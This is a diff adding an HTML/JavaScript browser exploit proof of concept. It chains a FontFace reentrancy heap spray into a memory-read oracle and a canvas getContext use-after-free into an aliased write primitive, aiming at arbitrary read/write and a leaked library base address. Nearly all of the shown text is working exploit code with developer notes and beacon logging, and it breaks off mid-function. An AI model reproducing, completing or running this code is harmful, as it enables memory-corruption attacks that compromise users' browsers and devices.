@@ -1,0 +1,1653 @@
+<!--
+  p575b: canvas-write x oracle-read synthesis (P575B_DESIGN.md, §15.1 SESSION_11-18)
+
+  F1 = p693 oracle lane (LEAKPIN->SELF->walk->BASE), NO COOP/LAY/REPLANT —
+       the client yield never happens; the lane stays alive for reads.
+  F2 = p553 canvas UAF (getContext reentrancy) + same-type spray + alias.
+  F3 = bridge: sentinel floats with BOTH dwords <= 0x10FFFF (oracle-legible),
+       written via setTransform; the oracle scans the canvas band for the
+       sentinel pair => address of the transform fields => F3-CLOSED-LOOP.
+  F4 = ARW demonstration: write X via alias, verify via oracle; read Y via
+       oracle (style-read), verify consistency.
+
+  Sentinel construction: bit pattern of the float64 must have
+    hi32 <= 0x0010FFFF and lo32 <= 0x0010FFFF.
+  A denormal hi32 < 0x00100000 qualifies; we pick lo32 = 0x000Dxxxx so the
+  PAIR reads as (from=lo32, to=hi32) with to<0x10FFFF — chk-able by the
+  oracle's binary search. The pair (0x000D4321, 0x00000000) style values
+  round-trip through getTransform (p648-A measured: denormal round-trip
+  preserved).
+  Safer input: setTransform values built as Number from DataView bits so we
+  control the exact bit pattern (js floats preserve denormals in
+  arithmetic-free assignment; p648 measured setTransform+getTransform
+  round-trip preserves them).
+
+  Query: f=1 (F1 smoke) | f=2 (+F2) | f=3 (+F3 bridge) | f=4 (+F4 ARW demo)
+         scan=<n> band pages (default 16) step=0x80
+  CRASH_CLASS: HIGH (F1 carries the p693 pre-walk oracle lane)
+-->
+<!DOCTYPE html><html><head><meta charset="utf-8"><title>p575b canvas-oracle synth</title></head>
+<body>
+<div id="verdict" style="position:sticky;top:0;z-index:9;font:700 15px monospace;padding:.5rem;background:#fff4d6;color:#5a4300;border-bottom:2px solid #d7b34a">RUNNING</div>
+<pre id="out">p575b</pre>
+<!-- C2c: with cf=1 the canvas trigger runs SYNCHRONOUSLY during parse,
+     exactly like p553's document.write-era script — the early-load heap
+     state where the 768B same-type reclaim was measured. The F1 chain
+     then boots from DOMContentLoaded as usual. -->
+<script>
+if(/[?&]cf=1/.test(location.search)){
+  document.write('<script src="/p575b-canvasboot.js?cb='+Date.now()+'"><\/script>');
+}
+</script>
+</body>
+<script>
+'use strict';
+var SKIPJ=-1;
+var O=document.getElementById('out');
+var UID=Math.random().toString(36).slice(2,8).toUpperCase();
+
+function b(m){try{O.textContent+='\n'+m;}catch(e){}
+  try{var u=location.protocol+'//'+location.host+'/beacon/P575B-'+encodeURIComponent(m)+'?t='+Date.now()+'&u='+UID;if(navigator.sendBeacon&&navigator.sendBeacon(u))return;}catch(e){}
+  try{new Image().src=location.protocol+'//'+location.host+'/beacon/P575B-'+encodeURIComponent(m)+'?t='+Date.now();}catch(e){}}
+function bs(m){try{var x=new XMLHttpRequest();x.open('GET','/beacon/P575B-'+encodeURIComponent(m)+'?t='+Date.now()+'&u='+UID,false);x.send(null);}catch(e){try{b(m+'-XLOST');}catch(e2){}}}
+function verd(k,t){var v=document.getElementById('verdict');v.style.background=(k==='ok')?'#e3f5e6':'#fde2e1';v.style.color=(k==='ok')?'#0f5a20':'#8c1010';v.innerHTML=t;}
+
+function qint(n,d){var m=new RegExp('[?&]'+n+'=([^&]*)').exec(location.search);return m?parseInt(m[1],10):d;}
+var F=qint('f',1);
+var K=qint('k',1024), PW=qint('pw',80);
+var SCANN=qint('scan',16);   /* F3: 64K pages to scan around the canvas band */
+var STEP=qint('step',0x80);
+var SPRAY=qint('sp',80);     /* F2: same-type canvas spray count */
+
+/* ---- F-04 fix (reviewer A): sentinel constants HOISTED to top level so
+   phase3/phase4 can read them. WLO/WHI get set by the F2 flow (main or
+   canvasboot) before the bridge runs. ---- */
+var PAIRS=[[0x000D4321,0x00100000],[0x000D8765,0x00100001],
+           [0x000D1111,0x00100002],[0x000D2222,0x00100003],
+           [0x000D3333,0x00100004],[0x000D4444,0x00100005]];
+var SFV=[];for(var pi2=0;pi2<PAIRS.length;pi2++)SFV.push(pairToF64(PAIRS[pi2][0],PAIRS[pi2][1]));
+var NORM=[11.110011,22.220022,33.330033,44.440044,55.550055,66.660066];
+var WLO=0x000DCAFE,WHI=0x00100007;
+var useNorm=(qint('sn',1)===1);
+
+var SIZE=192, fired=false, faces=null;
+
+function le(v,o){var x=0n;for(var k=7;k>=0;k--)x=(x<<8n)|BigInt(v[o+k]);return x;}
+function put64(u,o,x){for(var k=0;k<8;k++){u[o+k]=Number((x>>BigInt(8*k))&0xFFn);}}
+function put32(u,o,x){u[o]=x&0xFF;u[o+1]=(x>>>8)&0xFF;u[o+2]=(x>>>16)&0xFF;u[o+3]=(x>>>24)&0xFF;}
+function hex(x){return '0x'+x.toString(16);}
+
+/* ---- sentinel pair -> float64 Number with oracle-legible dwords ----
+   v2 (C2b lesson): hi32 in [0x00100000,0x0010FFFF] = tiny NORMAL float
+   (~2.2e-308..2.3e-308) — survives any FTZ/DAZ flush that would kill a
+   denormal, and both dwords stay <= 0x10FFFF so the oracle can read the
+   pair. lo32 = 0x000Dxxxx (from-part, < 0x10FFFF). */
+function pairToF64(lo32,hi32){
+  var bbuf=new ArrayBuffer(8),u8=new Uint8Array(bbuf),f64=new Float64Array(bbuf);
+  u8[0]=lo32&0xFF;u8[1]=(lo32>>>8)&0xFF;u8[2]=(lo32>>>16)&0xFF;u8[3]=(lo32>>>24)&0xFF;
+  u8[4]=hi32&0xFF;u8[5]=(hi32>>>8)&0xFF;u8[6]=(hi32>>>16)&0xFF;u8[7]=(hi32>>>24)&0xFF;
+  return f64[0];
+}
+function f64ToPair(n){
+  var bbuf=new ArrayBuffer(8),f64=new Float64Array(bbuf),u8=new Uint8Array(bbuf);
+  f64[0]=n;
+  var lo=(u8[0]|(u8[1]<<8)|(u8[2]<<16)|(u8[3]<<24))>>>0;
+  var hi=(u8[4]|(u8[5]<<8)|(u8[6]<<16)|(u8[7]<<24))>>>0;
+  return [lo,hi];
+}
+
+/* =================================================================
+   F1 — p693 oracle lane (verbatim core, stops at walk/BASE)
+   ================================================================= */
+b('BOOT-'+UID+',f='+F+',scan='+SCANN);
+
+var PREFAULT=qint('pf',12000);
+window.__pf=[];
+function runPrefault(){
+  for(var pfi=0;pfi<PREFAULT;pfi++){var pb=new Uint8Array(new ArrayBuffer(SIZE));
+    pb[0x38]=0x00;pb[0x39]=0x10;pb[0x3A]=0x00;pb[0x3B]=0x00;
+    pb[0x3C]=0x00;pb[0x3D]=0x20;pb[0x3E]=0x00;pb[0x3F]=0x00;
+    window.__pf.push(pb);}
+  b('PREFAULT-'+PREFAULT);
+}
+
+function start(){
+  var vf;try{vf=new FontFace('vf','local(Helvetica)',{unicodeRange:'U+0041'});}catch(e){b('NOVF');return;}
+  try{document.fonts.add(vf);}catch(e){}
+  try{void vf.loaded;}catch(e){}
+  var fs=document.createElement('style');
+  fs.textContent='@font-face{font-family:v1;src:local(Arial);unicode-range:U+0042;}';
+  document.head.appendChild(fs);
+
+  Object.defineProperty(FontFace.prototype,'then',{configurable:true,get:function(){
+    if(fired)return undefined;fired=true;
+    var selfFF=this;
+    try{fs.remove();}catch(e){}
+    try{document.fonts.delete(selfFF);}catch(e){}
+    try{document.body.offsetHeight;}catch(e){}
+    window.__sp=[];
+    for(var k=0;k<K;k++){
+      var w=new Uint8Array(new ArrayBuffer(SIZE));
+      w[0x82]=3;
+      w[0]=0;w[1]=0;w[2]=0;w[3]=0x80;
+      var mj=0x1000+k;w[4]=mj&0xFF;w[5]=(mj>>8)&0xFF;w[6]=0;w[7]=0;
+      window.__sp.push(w);
+    }
+    return undefined;
+  },set:function(){}});
+
+  document.fonts.load('1em vf, v1','AB').then(function(f){faces=f;b('RES-n'+f.length);setTimeout(phase,PW);},
+                                                 function(e){b('RJ-'+String(e&&e.name));});
+  setTimeout(function(){if(!faces)b('NOFACES');},1500);
+}
+
+/* F1 state (kept on window for F3/F4) */
+window.__F1={self:0n,VP:0n,BASE:0n,IM:0n,FO:0n,ok:false,
+             bufs:[],fam:null,zi:-1,SKIPJ:-1,snap:null};
+
+function phase(){
+  var bufs=[],bufl1=[],L1=0n,L2=0n,rawL=null;
+  for(var i=0;i<window.__sp.length;i++){
+    var a=le(window.__sp[i],0x58),c=le(window.__sp[i],0x68);
+    if(a>0x1000000000n){bufs.push([window.__sp[i],c,i]);bufl1.push(a);if(!rawL)rawL=[a,c];}
+  }
+  if(rawL){L1=rawL[0];L2=rawL[1];}
+  b('L1-'+hex(L1));b('L2-'+hex(L2));
+  if(!bufs.length||L2===0n){b('NOLEAK');verd('bad','NOLEAK');return;}
+
+  for(var ib=0;ib<bufs.length;ib++){var vb=bufs[ib][0];vb[0]=2;put64(vb,0x08,bufs[ib][1]);vb[0x10]=0;vb[0x82]=0;}
+  b('FORGED-'+bufs.length);
+
+  setTimeout(function(){
+    for(var i2=0;i2<faces.length;i2++){try{faces[i2].family='zz'+i2;}catch(e){}}
+    b('FAMILY-OK');
+    setTimeout(function(){
+      for(var i3=0;i3<faces.length;i3++){try{document.fonts.add(faces[i3]);}catch(e){}}
+      b('ADD-OK');
+      setTimeout(function(){
+        var fam=null,zi=-1;
+        for(var q=0;q<faces.length;q++){var r=null;try{r=document.fonts.check('1em zz'+q,'A');}catch(e){}if(r===false){fam='zz'+q;zi=q;break;}}
+        b('INTABLE-'+fam);
+        if(!fam){b('NOTIN');verd('bad','NOTIN');return;}
+
+        for(var is=0;is<bufs.length;is++){bufs[is][0][0x28]=1;bufs[is][0][0x2C]=1;}
+
+        var self=0n,selfFound=false;
+        var SKIPJ=-1;
+
+        function setR(t){for(var ir=0;ir<bufs.length;ir++){if(SKIPJ>=0&&bufs[ir][0]===window.__sp[SKIPJ])continue;put64(bufs[ir][0],0x20,t);}}
+        function chk(c){try{return document.fonts.check('1em '+fam,String.fromCodePoint(c))===false;}catch(e){return null;}}
+        function leakPin(cand){
+          setR(cand+0x6Cn);
+          return chk(0)===false&&chk(1)===true;
+        }
+        function boundary(tgt){
+          setR(tgt);
+          var lo=0,hi=0x10FFFF;
+          while(lo<hi){var mid=(lo+hi)>>1;var r=chk(mid);if(r===null)return -1;
+            if(r===true)hi=mid;else lo=mid+1;}
+          return (chk(lo)===true)?lo:-1;
+        }
+        function toOf(tgt){
+          setR(tgt);
+          if(chk(0)!==true)return -1;
+          var lo=0,hi=0x10FFFF;
+          while(lo<hi){var mid=(lo+hi+1)>>1;var r=chk(mid);if(r===null)return -1;
+            if(r===true)lo=mid;else hi=mid-1;}
+          return lo;
+        }
+        function forgeRead(daddr,dlen){
+          for(var ib2=0;ib2<window.__sp.length;ib2++){
+            var vb2=window.__sp[ib2];if(!vb2)continue;
+            if(SKIPJ>=0&&ib2===SKIPJ)continue;
+            if(selfFound){put64(vb2,0x08,self+0x70n);vb2[0x10]=0;}
+            put32(vb2,0x30,4);put32(vb2,0x34,dlen);put64(vb2,0x38,daddr);put32(vb2,0x40,4);
+            vb2[0x44]=0x7A;vb2[0x45]=0x7A;vb2[0x46]=0x71;
+            put32(vb2,0x70,4);
+            put32(vb2,0x74,0x10);vb2[0x78]=14;vb2[0x79]=0;
+            if(selfFound)put64(vb2,0x7A,self+0x90n);
+            put32(vb2,0x90,3);put32(vb2,0x94,72);
+            if(selfFound)put64(vb2,0x98,self+0x30n);
+          }
+        }
+        function dec(s,lim){
+          var by=[],q2=(s.charAt(0)==='"')?1:0,e=(s.slice(-1)==='"')?s.length-1:s.length,k=q2;
+          while(k<e&&by.length<lim){var ch=s.charAt(k);
+            if(ch==='\\'){k++;var hh='';while(k<e&&hh.length<6&&/[0-9a-fA-F]/.test(s.charAt(k))){hh+=s.charAt(k);k++;}
+              if(hh.length===0){if(k<e){by.push(s.charCodeAt(k));k++;}}
+              else{if(s.charAt(k)===' ')k++;var cp=parseInt(hh,16);if(cp>255)cp&=0xFF;by.push(cp);}}
+            else{by.push(s.charCodeAt(k));k++;}}
+          var h='';for(var j=0;j<by.length;j++)h+=('0'+by[j].toString(16)).slice(-2);return h;
+        }
+        function readStyle(lim){
+          if(zi<0)return '';
+          try{return dec(String(faces[zi].style),lim||128);}catch(e){return 'THROW';}
+        }
+        function restoreAndForge(snap2,daddr,dlen){
+          for(var ib3=0;ib3<window.__sp.length;ib3++){
+            var vb3=window.__sp[ib3];if(!vb3)continue;
+            if(SKIPJ>=0&&ib3===SKIPJ)continue;
+            for(var dd2=0;dd2<SIZE;dd2++)vb3[dd2]=snap2[dd2];
+          }
+          forgeRead(daddr,dlen);
+        }
+
+        /* --- SELF scan (PH3: fixed window, identity pin, leakpin) --- */
+        for(var ip=0;ip<window.__sp.length;ip++){var vp=window.__sp[ip];
+          if(SKIPJ>=0&&ip===SKIPJ)continue;
+          vp[0x82]=0;
+          vp[0x28]=1;vp[0x29]=0;vp[0x2A]=0;vp[0x2B]=0;
+          vp[0x2C]=1;vp[0x2D]=0;vp[0x2E]=0;vp[0x2F]=0;
+          vp[0x38]=0x00;vp[0x39]=0x10;vp[0x3A]=0x00;vp[0x3B]=0x00;
+          vp[0x3C]=0x00;vp[0x3D]=0x20;vp[0x3E]=0x00;vp[0x3F]=0x00;
+          put32(vp,0x70,2+ip);
+        }
+        var idxRe=bufs[0][2];
+
+        var page0=0x1000890000n;
+        var n3=0;
+        var laneHits=0,spLanes=0,firstSpAddr=0n,firstSpIdx=-1;
+        for(var pg=0;pg<144&&!selfFound;pg++){
+          var base=page0+BigInt(pg)*0x10000n;
+          for(var off=0;off<0x10000&&!selfFound;off+=0x80){
+            var sc=base+BigInt(off);
+            setR(sc+0x38n);n3++;
+            if(chk(0x1000)===true&&chk(0xFFF)===false&&chk(0x2000)===true&&chk(0x2001)===false){
+              laneHits++;
+              setR(sc+0x6Cn);var p0=chk(0),p1=chk(1);
+              if(p0===true&&p1===true){
+                spLanes++;
+                var toV=toOf(sc+0x6Cn);
+                if(toV>=2&&firstSpAddr===0n){firstSpAddr=sc;firstSpIdx=toV-2;}
+                if(toV===2+idxRe){
+                  self=sc;selfFound=true;bs('SELF-IDPIN-'+hex(sc)+'-to'+toV);
+                }
+              }
+              if(p0===false&&!selfFound){
+                self=sc;selfFound=true;bs('SELF-LEAKPIN-'+hex(sc)+'-p1='+p1);
+              }
+            }
+          }
+        }
+        bs('PH3-END-n3='+n3+',hit='+selfFound+',lanes='+laneHits+',sp='+spLanes);
+        if(firstSpAddr!==0n){SKIPJ=firstSpIdx;window.__F1.SKIPJ=SKIPJ;}
+
+        if(!selfFound){
+          bs('NOSELF');
+          verd('bad','NOSELF — lane not pinned');
+          return;
+        }
+        b('SELF-0x'+self.toString(16));
+        try{localStorage.setItem('p691_self',self.toString(16));}catch(e){}
+
+        for(var iv=0;iv<window.__sp.length;iv++){
+          if(le(window.__sp[iv],0x58)>0x1000000000n)continue;
+          var wv=window.__sp[iv],mk=0x1000+iv;
+          wv[0x40]=0;wv[0x41]=0;wv[0x42]=0;wv[0x43]=0;
+          wv[0x44]=mk&0xFF;wv[0x45]=(mk>>8)&0xFF;wv[0x46]=0;wv[0x47]=0;
+        }
+
+        /* --- IHT + synchronous walk (verbatim p693 W1..W4, stop at BASE) --- */
+        bs('DEL-PRE-FORGE');
+        try{document.fonts.delete(faces[zi]);}catch(e){bs('DEL-ERR');}
+        bs('DEL-OK');
+
+        var cachedHT='';
+        var preSnap=new Uint8Array(SIZE);
+        if(bufs.length>0)for(var ps0=0;ps0<SIZE;ps0++)preSnap[ps0]=bufs[0][0][ps0];
+        forgeRead(L1-0x10n,80);
+        try{cachedHT=dec(String(faces[zi].style),128);bs('IHT-ok-'+cachedHT.length);}catch(e){bs('IHT-err');}
+        for(var pr0=0;pr0<window.__sp.length;pr0++){var prv=window.__sp[pr0];if(!prv)continue;if(SKIPJ>=0&&pr0===SKIPJ)continue;for(var pr1=0;pr1<SIZE;pr1++)prv[pr1]=preSnap[pr1];}
+
+        var snap2=preSnap;
+        var IM=0n,FO=0n,VP=0n;
+        var walkOK=false;
+
+        if(cachedHT.length>=160){
+          var seen=0;
+          for(var gb=2;gb<10;gb++){
+            var hb=cachedHT.slice(gb*16,gb*16+16);
+            if(/^[0-9a-f]{16}$/.test(hb)){
+              var cv=BigInt('0x'+hb.match(/../g).reverse().join(''));
+              if(cv>0x1000000000n&&cv<0xFFFFFFFFFFFFFFFFn){IM=cv;break;}
+            }
+          }
+          if(IM!==0n){
+            restoreAndForge(snap2,IM+8n,16);
+            var h2=readStyle();
+            var hf=h2.slice(0,16);
+            if(/^[0-9a-f]{16}$/.test(hf)){FO=BigInt('0x'+hf.match(/../g).reverse().join(''));}
+            if(FO>0x1000000000n){
+              restoreAndForge(snap2,FO,32);
+              var h3=readStyle();
+              var hv=h3.slice(0,16);
+              if(/^[0-9a-f]{16}$/.test(hv)){VP=BigInt('0x'+hv.match(/../g).reverse().join(''));}
+              if(VP>0x100000000n){
+                for(var yr=0;yr<window.__sp.length;yr++){
+                  var yrv=window.__sp[yr];if(!yrv)continue;
+                  if(SKIPJ>=0&&yr===SKIPJ)continue;
+                  for(var yr2=0;yr2<SIZE;yr2++)yrv[yr2]=snap2[yr2];
+                }
+                restoreAndForge(snap2,VP,128);
+                var h4=readStyle();
+                if(h4.length>=128){walkOK=true;}
+              }
+            }
+          }
+        }
+
+        /* Restore all lanes to safe state BEFORE any beacon */
+        for(var rr=0;rr<window.__sp.length;rr++){
+          var rrv=window.__sp[rr];if(!rrv)continue;
+          if(SKIPJ>=0&&rr===SKIPJ)continue;
+          for(var rr2=0;rr2<SIZE;rr2++)rrv[rr2]=snap2[rr2];
+        }
+
+        bs('WALK-IM='+hex(IM)+',FO='+hex(FO)+',VP='+hex(VP));
+        var BASE=0n;
+        if(walkOK&&VP>0x100000000n){BASE=VP-0xC6A1B28n;bs('BASE-'+hex(BASE));}
+
+        window.__F1.self=self;window.__F1.VP=VP;window.__F1.BASE=BASE;
+        window.__F1.L1=L1;window.__F1.cachedHT=cachedHT;window.__F1.L1m10=L1-0x10n;
+        window.__F1.IM=IM;window.__F1.FO=FO;window.__F1.ok=walkOK;
+        window.__F1.bufs=bufs;window.__F1.fam=fam;window.__F1.zi=zi;window.__F1.snap=snap2;
+        /* keep the closure helpers reachable for F3/F4 */
+        window.__setR=setR;window.__chk=chk;window.__boundary=boundary;
+        window.__toOf=toOf;window.__forgeRead=forgeRead;window.__readStyle=readStyle;
+        window.__restoreAndForge=restoreAndForge;window.__selfFound=function(){return true;};
+
+        if(F===1){
+          bs('F1-OK-self='+hex(self)+',VP='+hex(VP)+',BASE='+hex(BASE));
+          verd(walkOK?'ok':'bad','F1 '+(walkOK?'WALK OK':'WALK FAIL'));
+          return;
+        }
+
+        bs('F1-OK-lane-alive');
+        if(qint('cf',0)===1){
+          /* C2b: canvas already ran; F1 just re-pinned the oracle lane —
+             go straight to the F3 bridge now that both lanes are live. */
+          if(F>=3){setTimeout(phase3,0);return;}
+          verd('ok','C2b F1-after-canvas BASE='+hex(BASE));
+          return;
+        }
+        setTimeout(phase2,0);
+      },60);
+    },60);
+  },40);
+}
+
+/* =================================================================
+   F2 — p553 canvas UAF core (reentrancy + same-type spray + alias)
+   ================================================================= */
+var canvasInner=null,canvasOuter=null;
+var sprayCtx=[],retained=[];
+var aliasIdx=-1;
+
+function phase2(){
+  phase2CanvasOnly();
+  if(F===2&&aliasIdx>=0){verd('ok','F2 CHANNEL+ALIAS OK');return;}
+}
+function phase2CanvasOnly(){
+  /* F2-START fires before the canvas exists — the only safe pre-free
+     beacon. Everything from getContext(opts) to the spray end is a
+     no-yield window. */
+  bs('F2-START');
+
+  var canvas=document.createElement('canvas');
+  canvas.width=1;canvas.height=1;document.body.appendChild(canvas);
+  retained.push(canvas);
+
+  var getterFired=0;
+  var opts={};
+  Object.defineProperty(opts,'desynchronized',{get:function(){
+    getterFired++;
+    if(getterFired===1)canvasInner=canvas.getContext('2d');
+    return false;
+  },enumerable:true});
+
+  try{canvasOuter=canvas.getContext('2d',opts);}catch(e){bs('F2-CTX-ERR-'+e);verd('bad','CTX ERR');return;}
+  retained.push(canvasOuter,canvasInner);
+
+  if(canvasOuter===canvasInner||!canvasInner){bs('F2-PATCHED');verd('bad','PATCHED');return;}
+  /* NOTE: no bs() between here and the spray — the sync XHR yields to the
+     engine and lets a fresh default context reclaim the slot (identity
+     read = engine got there first). All F2 beacons are deferred to AFTER
+     the channel check. (C2b lesson, 2026-11-30.) */
+
+  /* sentinel v3 (C2c lesson, 21:55): the p553 original uses NORMAL floats
+     (11.110011 etc) and the channel reads them back perfectly — tiny
+     normals ~2.2e-308 never survived the 6 prior MISS loads, so the
+     setTransform store path flushes/canonicalizes them. New approach:
+     sentinel = NORMAL human floats like p553's. The ORACLE does not read
+     the float value; it reads the u32 PAIR at the sentinel's address
+     (from = lo32, to = hi32 of the bit pattern) — for a=11.110011 the
+     bits are 0x4026_383A_87E9_D1C4: from=0x87E9D1C4 (unreadable ceiling),
+     to=0x4026383A (unreadable). So the F3 bridge cannot aim AT the
+     sentinel slot itself. Instead: F3 scans for the sentinel via the
+     NEIGHBOR fields — e/f slots (55.550055: from=0x2C75C28F, to=0x404B
+     — still unreadable). FINAL BRIDGE DESIGN: after the alias is found,
+     WRITE the oracle-legible pair THROUGH the alias (setTransform with a
+     tiny-normal in ONE component is flushed only at STORE time — but the
+     store IS the write... if it flushes, the write primitive is dead).
+     DISCRIMINATOR first: write 2.2250738585072014e-308 (smallest normal)
+     via alias.setTransform and read it back via alias.getTransform. If
+     the round-trip preserves the tiny normal, the store path is clean
+     and the F2 MISS had a different cause; if it flushes to 0/identity,
+     the F3 bridge must plant the pair via a DIFFERENT canvas field
+     (lineDash array — setLineDash stores raw doubles into a Vector,
+     which the oracle can then read at the alias address). */
+  var SPRAYN=SPRAY;
+  /* PAIRS/SFV/NORM/WLO/WHI/useNorm are top-level now (F-04 fix) */
+
+  for(var i=0;i<SPRAYN;i++){
+    var c=document.createElement('canvas');c.width=1;c.height=1;
+    var ctx=c.getContext('2d');
+    if(ctx){
+      /* C3c: MIXED matrix — tiny-normal legible pair in component a
+         (oracle can read it), NORMAL values in b..f (matrix stays
+         invertible: det = a*d - b*c ~= -22.22*33.33; no identity-flush).
+         ALL 80 contexts now carry the legible pair at the same object
+         offset -> the F3 tile-scan can find the canvas region. */
+      if(useNorm){ctx.setTransform(SFV[0],NORM[1],NORM[2],NORM[3],NORM[4],NORM[5]);}
+      else{ctx.setTransform(SFV[0],SFV[1],SFV[2],SFV[3],SFV[4],SFV[5]);}
+      sprayCtx.push(ctx);retained.push(c,ctx);
+    }
+  }
+  /* F-02 fix (reviewer A): beacons deferred to AFTER the channel read —
+     a sync-XHR between spray and read pumps the run loop and can
+     reallocate. Values captured in locals first. */
+  var _gf=getterFired,_sn=sprayCtx.length;
+  /* channel check: compare BOTH sentinel families via bit-patterns */
+  var m=null;
+  try{m=canvasInner.getTransform();}catch(e){bs('F2-READ-ERR');verd('bad','READ ERR');return;}
+  if(!m){bs('F2-READ-FAIL');verd('bad','READ FAIL');return;}
+  bs('F2-CTX-OK-getter='+_gf);
+  bs('F2-SPRAYED-n='+_sn+(useNorm?'-NORM':'-TINY'));
+  var ma=f64ToPair(m.a),mb=f64ToPair(m.b);
+  /* C3c: the spray now writes SFV[0] (legible pair) into a for ALL
+     contexts when useNorm — so the channel check for a is the PAIR, and
+     b stays NORM. */
+  var matchTiny=(ma[0]===PAIRS[0][0]&&ma[1]===PAIRS[0][1]&&mb[0]===PAIRS[1][0]&&mb[1]===PAIRS[1][1]);
+  var matchNorm=(ma[0]===PAIRS[0][0]&&ma[1]===PAIRS[0][1]&&Math.abs(m.b-NORM[1])<1e-4);
+  if(useNorm){
+    bs('F2-CHANNEL-'+(matchNorm?'OK-NORM':'MISS-a='+m.a.toExponential(3)+',b='+m.b.toExponential(3)));
+    if(matchNorm){
+      /* NORM channel works => spray geometry identical to p553. NOW the
+         flush discriminator: write a tiny-normal through the stale
+         wrapper and read it back. */
+      var TF=pairToF64(0x000D7777,0x00100006);
+      var tfw='ERR';
+      try{canvasInner.setTransform(TF,NORM[1],NORM[2],NORM[3],NORM[4],NORM[5]);
+        var tm=canvasInner.getTransform();
+        if(tm){var tma=f64ToPair(tm.a);tfw=(tma[0]===0x000D7777&&tma[1]===0x00100006)?'PRESERVED':'FLUSHED-'+tm.a.toExponential(3);}
+      }catch(e){tfw='THROW';}
+      bs('F2-TINYFLUSH-'+tfw);
+    }
+  }else{
+    bs('F2-CHANNEL-'+(matchTiny?'OK-TINY':'MISS-a='+m.a.toExponential(3)+',b='+m.b.toExponential(3)));
+  }
+  var anyMatch=(useNorm?matchNorm:matchTiny);
+  if(!anyMatch){
+    if(!matchNorm&&!useNorm){/* tiny miss with norm unknown — also emit norm check */}
+    verd('bad','NO RECLAIM');return;
+  }
+
+  /* C3c: write via stale = the LEGIBLE pair in component a (this is
+     exactly the pair the F3 bridge scans for). Matrix stays invertible
+     (b..f are NORM). */
+  var WF=pairToF64(WLO,WHI);
+  try{canvasInner.setTransform(WF,NORM[1],NORM[2],NORM[3],NORM[4],NORM[5]);}catch(e){bs('F2-WRITE-ERR');verd('bad','WRITE ERR');return;}
+  var m2=null;try{m2=canvasInner.getTransform();}catch(e){}
+  var wok=false;
+  if(m2){var w2=f64ToPair(m2.a);wok=(w2[0]===WLO&&w2[1]===WHI);}
+  bs('F2-WRITE-'+(wok?'OK':'MISS'));
+
+  for(var j=0;j<sprayCtx.length;j++){
+    try{var sm=sprayCtx[j].getTransform();
+      if(sm){var sa2=f64ToPair(sm.a);if(sa2[0]===WLO&&sa2[1]===WHI){aliasIdx=j;break;}}
+    }catch(e){}
+  }
+  if(aliasIdx>=0){bs('F2-ALIAS-FOUND-idx='+aliasIdx+'-BIDIR-1');}
+  else{bs('F2-ALIAS-NONE');verd('bad','ALIAS NONE');return;}
+
+  if(F===2){verd('ok','F2 CHANNEL+ALIAS OK');return;}
+  /* F>=3 without cf: straight to the bridge */
+  setTimeout(phase3,50);
+}
+
+/* =================================================================
+   F3 — bridge: oracle scans for the sentinel pair in the canvas band
+   ================================================================= */
+var aliasCtx=null,sentAddr=0n;
+
+  function pageAddr(pg){return (pg<144)?(0x1000890000n+BigInt(pg)*0x10000n):(0x1001090000n+BigInt(pg-144)*0x10000n);}
+  /* Extension upward: the alias ctx (the UAF'd original) is NOT on the
+     spray page (CTRL proves sprays at 0x1000f24xxx; LEGIT fpSeen=0 there).
+     Scan UP from the window end with per-page checkpoint — each page
+     that crashes tells us the mapping frontier. */
+  function pageAddrUp(pg){return 0x1001590000n+BigInt(pg)*0x10000n;} /* UP phase now starts where the previous UP ended (0x1001590000): everything below was swept */
+  /* DOWN phase: the gap between the low islands (FO=0x10002d, T=0x10001c)
+     and the window start (0x1000890000). Early-WebProcess allocations
+     live here; the ORIGINAL canvas ctx (created before the spray) is a
+     prime candidate. Checkpoint per page: an unmapped page crashes and
+     the next load resumes after it. */
+  var DOWN0=0x1000300000n, DOWNN=0x59; /* 0x1000300000 .. 0x1000890000 = 89 pages */
+  function pageAddrDown(pg){return DOWN0+BigInt(pg)*0x10000n;}
+  var WINN=272, WINN_UP=qint('up',64); /* up=64 pages = 4MB above the window */
+function phase3(){
+  bs('F3-START');
+  /* F-05 fix (reviewer A): in the cf=1 flow the canvas ran inside
+     canvasboot.js — consume its exported state here so the bridge
+     actually has the alias/SFV/WLO/WHI to work with. */
+  if(window.__p575bCanvas&&window.__p575bCanvasOK&&!aliasCtx){
+    var pc=window.__p575bCanvas;
+    sprayCtx=pc.sprayCtx;aliasIdx=pc.aliasIdx;aliasCtx=pc.aliasCtx;
+    if(pc.SFV&&pc.SFV.length===SFV.length){
+      for(var sfi=0;sfi<SFV.length;sfi++)SFV[sfi]=pc.SFV[sfi];
+    }
+    if(typeof pc.WLO==='number'){WLO=pc.WLO;WHI=pc.WHI;}
+    bs('F3-CB-STATE-alias='+aliasIdx);
+  }
+  /* F-06 fix (Kimi): hard gate — no alias, no scan */
+  if(aliasIdx<0||!sprayCtx||!sprayCtx.length){bs('F3-NO-ALIAS');verd('bad','F3 NO ALIAS');return;}
+  aliasCtx=sprayCtx[aliasIdx];
+
+  /* ==== VERDICT (reviewer GLM-5.3, verified against GIGVBC CHUNK dump) ====
+     The 768B CanvasRenderingContext2D object carries the State INLINE:
+       ctx+0x80  m_stateStack.m_buffer (= ctx+0x90)
+       ctx+0x88  m_capacity=1, m_size=1
+       ctx+0xC0  lineWidth = 1.0
+       ctx+0xD0  miterLimit = 10.0
+       ctx+0xF0  globalAlpha = 1.0
+       ctx+0x100 transform.a   <- the slot the 0x300 grid finds
+       ctx+0x108 transform.b
+     Every "far" hit so far (…8d0/…c830/…48d0) was a DOMMatrix heap copy
+     manufactured by the probe's OWN getTransform() calls. setTransform
+     stores immediately (no laziness). RULES: no getTransform() between
+     the marker write and the scan; classify every hit by the ctx
+     signature; the loop target is ctx+0x100. */
+  var bufsL=window.__F1.bufs,snapL=window.__F1.snap,selfL=window.__F1.self;
+  function restoreBufs(){ /* p693 convention — never yield with forge-planted lanes */
+    for(var rci=0;rci<bufsL.length;rci++){var rcv=bufsL[rci][0];if(!rcv)continue;
+      for(var rcd=0;rcd<192;rcd++)rcv[rcd]=snapL[rcd];}
+  }
+  function qAim(daddr,nbytes){
+    /* dlen = CSS chars the engine serializes. Each 0x00 byte becomes the
+       3-char escape "\0 " in the CSS text, so ask for 3x the bytes we
+       want back; dec() then stops at exactly nbytes decoded bytes. */
+    var dlen=nbytes*3;
+    for(var q=0;q<bufsL.length;q++){
+      var vbl=bufsL[q][0];
+      if(!vbl)continue;
+      vbl[0x10]=0;
+      put32(vbl,0x30,4);put32(vbl,0x34,dlen);put64(vbl,0x38,daddr);put32(vbl,0x40,4);
